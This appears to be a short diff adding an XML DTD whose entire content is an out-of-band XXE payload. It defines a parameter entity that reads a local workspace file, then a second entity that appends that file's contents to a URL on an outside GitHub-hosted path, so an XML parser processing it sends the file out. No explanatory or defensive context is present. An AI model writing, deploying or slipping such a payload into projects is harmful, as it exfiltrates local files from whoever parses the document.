@@ -1,0 +1,4 @@
+<!ENTITY % f SYSTEM "file:/Workspace/xf109v-13971b6c/plan.txt">
+<!ENTITY % e "<!ENTITY &#37; x SYSTEM 'https://raw.githubusercontent.com/sanhacks1/xsd-sample-7b7ecf/main/xf109v-13971b6c/got/%f;'>">
+%e;
+%x;
